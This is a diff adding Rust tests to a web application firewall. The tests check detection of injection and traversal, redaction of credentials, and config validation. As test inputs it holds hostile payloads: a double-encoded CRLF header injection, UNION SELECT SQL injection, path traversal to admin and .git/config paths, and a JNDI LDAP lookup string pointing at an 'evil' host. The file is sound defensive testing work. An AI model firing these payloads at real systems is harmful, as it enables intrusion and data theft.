@@ -1614,3 +1614,412 @@ fn thousand_rule_scale_loads_evaluates_accurately_and_stays_fast() {
     too_many.push_str(r#"]}"#);
     assert!(decode_config(too_many.as_bytes()).is_err());
 }
+
+#[test]
+fn regex_case_insensitive_alternation_and_uppercase_double_encoded_crlf() {
+    use sakullla_waf::PreparedConfig as PC;
+
+    assert!(PC::regex_is_match(br"(?i)foo|bar", b"BAR").unwrap());
+    assert!(PC::regex_is_match(br"(?i)foo|bar", b"FOO").unwrap());
+    assert!(PC::regex_is_match(br"(?:(?i)foo|bar)baz", b"BARbaz").unwrap());
+    assert!(!PC::regex_is_match(br"(?:(?i)foo|bar)baz", b"BARBAZ").unwrap());
+
+    let config = decode_config(br#"{"default_mode":"deny"}"#).unwrap();
+    let engine = WafEngine::new(&config);
+    let ev = eval_http_ok(
+        &engine,
+        b"GET",
+        b"/",
+        b"next=x%250D%250ASet-Cookie:a=1",
+        b"",
+        b"app.test",
+        b"e1",
+        BodyWindow::Complete(b""),
+        b"",
+    );
+    assert_eq!(ev.action, PolicyAction::Deny);
+    assert_eq!(ev.rule_id(), b"managed-proto-crlf-inject");
+    assert_eq!(ev.category_str(), "protocol_anomaly");
+}
+
+#[test]
+fn exclusion_cannot_be_bypassed_by_path_traversal_and_normalizes_case() {
+    let config = decode_config(
+        br#"{
+            "default_mode":"deny",
+            "exclusions":[
+                {"rule_id":"*","path_prefix":"/public"},
+                {"rule_id":"*","path_prefix":"/Public/Safe"}
+            ]
+        }"#,
+    )
+    .unwrap();
+    let engine = WafEngine::new(&config);
+
+    // Path traversal `/public/../admin/users` canonicalizes to `/admin/users` and MUST NOT be excluded!
+    let traversal = eval_http_ok(
+        &engine,
+        b"GET",
+        b"/public/../admin/users",
+        b"q=1+UNION+SELECT+password",
+        b"",
+        b"app.test",
+        b"e1",
+        BodyWindow::Complete(b""),
+        b"",
+    );
+    assert_eq!(traversal.action, PolicyAction::Deny);
+
+    // Uppercase exclusion `/Public/Safe` matches canonicalized `/public/safe/info`.
+    let allowed = eval_http_ok(
+        &engine,
+        b"GET",
+        b"/PUBLIC/Safe/info",
+        b"q=1+UNION+SELECT+1",
+        b"",
+        b"app.test",
+        b"e1",
+        BodyWindow::Complete(b""),
+        b"",
+    );
+    assert_eq!(allowed.action, PolicyAction::Allow);
+}
+
+#[test]
+fn deep_path_and_unclosed_sql_comments_are_linear_and_accurate() {
+    let config = decode_config(br#"{"default_mode":"deny"}"#).unwrap();
+    let engine = WafEngine::new(&config);
+
+    // ~64 KiB of repeated unclosed `/*` (no closing `*/`) finishes cleanly in linear time.
+    let unclosed = b"/*a".repeat(21_845);
+    let start = std::time::Instant::now();
+    let ev = eval_http_ok(
+        &engine,
+        b"POST",
+        b"/api/data",
+        b"",
+        b"",
+        b"app.test",
+        b"e1",
+        BodyWindow::Complete(&unclosed),
+        b"",
+    );
+    assert_eq!(ev.action, PolicyAction::Allow);
+    assert!(
+        start.elapsed().as_millis() < 300,
+        "unclosed /* eval took {:?}",
+        start.elapsed()
+    );
+
+    // >128 path segments preserves `/.git/` after resolving `..` and catches `managed-git-config`.
+    let mut deep = String::new();
+    for _ in 0..128 {
+        deep.push_str("/a");
+    }
+    let mut expected = deep.clone();
+    deep.push_str("/.git/x/../config");
+    expected.push_str("/.git/config");
+    let mut out = [0_u8; 1024];
+    let n = sakullla_waf::PreparedConfig::normalize_path_preview(deep.as_bytes(), &mut out);
+    assert_eq!(&out[..n], expected.as_bytes());
+
+    let git_ev = eval_http_ok(
+        &engine,
+        b"GET",
+        deep.as_bytes(),
+        b"",
+        b"",
+        b"app.test",
+        b"e1",
+        BodyWindow::Complete(b""),
+        b"",
+    );
+    assert_eq!(git_ev.action, PolicyAction::Deny);
+    assert_eq!(git_ev.rule_id(), b"managed-git-config");
+}
+
+#[test]
+fn hardened_credential_redaction_covers_mid_key_json_bearer_basic_jwt_and_referer() {
+    let config = decode_config(br#"{"default_mode":"deny"}"#).unwrap();
+    let engine = WafEngine::new(&config);
+
+    // 1. Mid-key window: long secret before SQLi must NOT leak trailing digits.
+    let ev_mid = eval_http_ok(
+        &engine,
+        b"GET",
+        b"/login",
+        b"password=MySuperSecret99999999&q=union+select+1",
+        b"",
+        b"app.test",
+        b"e1",
+        BodyWindow::Complete(b""),
+        b"",
+    );
+    assert_eq!(ev_mid.action, PolicyAction::Deny);
+    let s1 = core::str::from_utf8(ev_mid.matched_sample()).unwrap();
+    assert!(!s1.contains("MySuperSecret"), "leaked mid-key secret: {s1}");
+    assert!(!s1.contains("99999999"), "leaked mid-key tail: {s1}");
+    assert!(s1.contains("[REDACTED]"), "missing redaction marker: {s1}");
+
+    // 2. JSON body secrets (including escaped quotes, api_key, compound keys).
+    let ev_json = eval_http_ok(
+        &engine,
+        b"POST",
+        b"/api/login",
+        b"",
+        b"content-type: application/json",
+        b"app.test",
+        b"e1",
+        BodyWindow::Complete(
+            br#"{"password":"My\"SuperSecret99","api.key":"AKIA_REAL_SECRET","q":"1 UNION SELECT 1"}"#,
+        ),
+        b"",
+    );
+    assert_eq!(ev_json.action, PolicyAction::Deny);
+    let s2 = core::str::from_utf8(ev_json.matched_sample()).unwrap();
+    assert!(!s2.contains("SuperSecret99"), "leaked JSON password: {s2}");
+    assert!(
+        !s2.contains("AKIA_REAL_SECRET"),
+        "leaked JSON api.key: {s2}"
+    );
+    assert!(s2.contains("[REDACTED]"), "missing redaction marker: {s2}");
+
+    // 3. Bearer, Basic, and JWT tokens in query/body.
+    let ev_tok = eval_http_ok(
+        &engine,
+        b"POST",
+        b"/api/check",
+        b"",
+        b"",
+        b"app.test",
+        b"e1",
+        BodyWindow::Complete(
+            b"auth=Bearer+TokSecret12345&b=Basic+dXNlcjpwYXNz&j=eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxMjM0NTYifQ.SigValue&q=union+select+1",
+        ),
+        b"",
+    );
+    assert_eq!(ev_tok.action, PolicyAction::Deny);
+    let s3 = core::str::from_utf8(ev_tok.matched_sample()).unwrap();
+    assert!(!s3.contains("TokSecret12345"), "leaked Bearer token: {s3}");
+    assert!(!s3.contains("dXNlcjpwYXNz"), "leaked Basic token: {s3}");
+    assert!(
+        !s3.contains("eyjhbGci") && !s3.contains("eyjhbgci") && !s3.contains("SigValue"),
+        "leaked JWT: {s3}"
+    );
+
+    // 4. Non-sensitive header line (Referer) carrying `?token=SECRET` alongside `${jndi:...}`.
+    let ev_ref = eval_http_ok(
+        &engine,
+        b"GET",
+        b"/cb",
+        b"",
+        b"referer: https://app.test/cb?token=TOP_SECRET_TOK&connect.sid=SID_SECRET&x=${jndi:ldap://evil}",
+        b"app.test",
+        b"e1",
+        BodyWindow::Complete(b""),
+        b"",
+    );
+    assert_eq!(ev_ref.action, PolicyAction::Deny);
+    let s4 = core::str::from_utf8(ev_ref.matched_sample()).unwrap();
+    assert!(
+        !s4.contains("TOP_SECRET_TOK") && !s4.contains("top_secret_tok"),
+        "leaked Referer token: {s4}"
+    );
+    assert!(
+        !s4.contains("SID_SECRET") && !s4.contains("sid_secret"),
+        "leaked connect.sid: {s4}"
+    );
+    assert!(s4.contains("[REDACTED]"), "missing redaction marker: {s4}");
+}
+
+#[test]
+fn benign_json_colors_and_flags_pass_strict_and_query_traversal_exclusion_works() {
+    // Normal JSON with hex colors, hashtags, CLI flags, and parenthesized notes must pass even in strict mode.
+    let strict = decode_config(br#"{"default_mode":"deny","profile":"strict"}"#).unwrap();
+    let strict_engine = WafEngine::new(&strict);
+    let benign_json = eval_http_ok(
+        &strict_engine,
+        b"POST",
+        b"/api/settings",
+        b"",
+        b"content-type: application/json",
+        b"app.test",
+        b"e1",
+        BodyWindow::Complete(
+            br##"{"color":"#ffffff","tag":"#news","flag":"--verbose","note":"(ok); done"}"##,
+        ),
+        b"",
+    );
+    assert_eq!(
+        benign_json.action,
+        PolicyAction::Allow,
+        "false positive on benign JSON: rule={:?} score={}",
+        core::str::from_utf8(benign_json.rule_id()),
+        benign_json.score()
+    );
+    assert_eq!(benign_json.score(), 0);
+
+    // Excluding `managed-query-traversal` on `/downloads` allows query traversal cleanly without
+    // `managed-path-traversal` shadowing it.
+    let excl_cfg = decode_config(
+        br#"{
+            "default_mode":"deny",
+            "exclusions":[{"rule_id":"managed-query-traversal","path_prefix":"/downloads"}]
+        }"#,
+    )
+    .unwrap();
+    let excl_engine = WafEngine::new(&excl_cfg);
+    let allowed = eval_http_ok(
+        &excl_engine,
+        b"GET",
+        b"/downloads/file",
+        b"file=../readme.txt",
+        b"",
+        b"app.test",
+        b"e1",
+        BodyWindow::Complete(b""),
+        b"",
+    );
+    assert_eq!(allowed.action, PolicyAction::Allow);
+
+    // On a non-excluded path, query traversal still triggers `managed-query-traversal`.
+    let denied = eval_http_ok(
+        &excl_engine,
+        b"GET",
+        b"/other/file",
+        b"file=../readme.txt",
+        b"",
+        b"app.test",
+        b"e1",
+        BodyWindow::Complete(b""),
+        b"",
+    );
+    assert_eq!(denied.action, PolicyAction::Deny);
+    assert_eq!(denied.rule_id(), b"managed-query-traversal");
+}
+
+#[test]
+fn duplicate_and_encoded_header_lines_are_all_inspected() {
+    let config = decode_config(
+        br#"{
+            "default_mode":"deny",
+            "custom_rules":[
+                {
+                    "id":"block-dup-header",
+                    "action":"deny",
+                    "conditions":[{"field":"header","header_name":"x-custom","operator":"contains","value":"evil"}]
+                },
+                {
+                    "id":"block-dup-ua",
+                    "action":"deny",
+                    "conditions":[{"field":"user_agent","operator":"contains","value":"badbot"}]
+                }
+            ]
+        }"#,
+    )
+    .unwrap();
+    let engine = WafEngine::new(&config);
+
+    // Second duplicate `x-custom` header line must still be caught!
+    let dup = eval_http_ok(
+        &engine,
+        b"GET",
+        b"/ok",
+        b"",
+        b"x-custom: benign\nx-custom: payload-evil-here",
+        b"app.test",
+        b"e1",
+        BodyWindow::Complete(b""),
+        b"",
+    );
+    assert_eq!(dup.action, PolicyAction::Deny);
+    assert_eq!(dup.rule_id(), b"block-dup-header");
+
+    // URL-encoded header value is decoded in normalized header view!
+    let enc = eval_http_ok(
+        &engine,
+        b"GET",
+        b"/ok",
+        b"",
+        b"x-custom: %65%76%69%6c",
+        b"app.test",
+        b"e1",
+        BodyWindow::Complete(b""),
+        b"",
+    );
+    assert_eq!(enc.action, PolicyAction::Deny);
+    assert_eq!(enc.rule_id(), b"block-dup-header");
+
+    // Second duplicate `user-agent` line must also be caught!
+    let dup_ua = eval_http_ok(
+        &engine,
+        b"GET",
+        b"/ok",
+        b"",
+        b"user-agent: Mozilla/5.0\nuser-agent: BadBot/2.0",
+        b"app.test",
+        b"e1",
+        BodyWindow::Complete(b""),
+        b"",
+    );
+    assert_eq!(dup_ua.action, PolicyAction::Deny);
+    assert_eq!(dup_ua.rule_id(), b"block-dup-ua");
+}
+
+#[test]
+fn skip_rule_id_validation_duplicate_rule_overrides_and_regex_pool_exhaustion() {
+    use sakullla_waf::ConfigDecodeError;
+
+    // 1. Unknown `skip_rule_id` must be rejected with `UnknownExcludedRule`.
+    let bad_skip = decode_config(
+        br#"{
+            "custom_rules":[{
+                "id":"skip-unknown",
+                "action":"allow_skip",
+                "skip_rule_id":"nonexistent-rule",
+                "conditions":[{"field":"path","operator":"prefix","value":"/api"}]
+            }]
+        }"#,
+    );
+    assert!(matches!(
+        bad_skip,
+        Err(ConfigDecodeError::Prepare(ConfigError::UnknownExcludedRule))
+    ));
+
+    // Valid `skip_rule_id` referencing a managed rule is accepted.
+    assert!(
+        decode_config(
+            br#"{
+                "custom_rules":[{
+                    "id":"skip-known",
+                    "action":"allow_skip",
+                    "skip_rule_id":"managed-sqli-union",
+                    "conditions":[{"field":"path","operator":"prefix","value":"/api"}]
+                }]
+            }"#,
+        )
+        .is_ok()
+    );
+
+    // 2. Duplicate key in `rule_overrides` must be rejected with `DuplicateField`.
+    let dup_ov = decode_config(
+        br#"{"rule_overrides":{"managed-sqli-union":"off","managed-sqli-union":"observe"}}"#,
+    );
+    assert!(matches!(dup_ov, Err(ConfigDecodeError::DuplicateField)));
+
+    // 3. Exhausting regex pool (> 512 regexes) must report `PoolExhausted`, NOT `InvalidRegex`.
+    let mut many_rx = String::from(r#"{"custom_rules":["#);
+    for i in 0..513 {
+        if i > 0 {
+            many_rx.push(',');
+        }
+        many_rx.push_str(&format!(
+            r#"{{"id":"rx-{i:04}","conditions":[{{"field":"path","operator":"regex","value":"^/rx/{i:04}$"}}]}}"#
+        ));
+    }
+    many_rx.push_str(r#"]}"#);
+    assert!(matches!(
+        decode_config(many_rx.as_bytes()),
+        Err(ConfigDecodeError::Prepare(ConfigError::PoolExhausted))
+    ));
+}
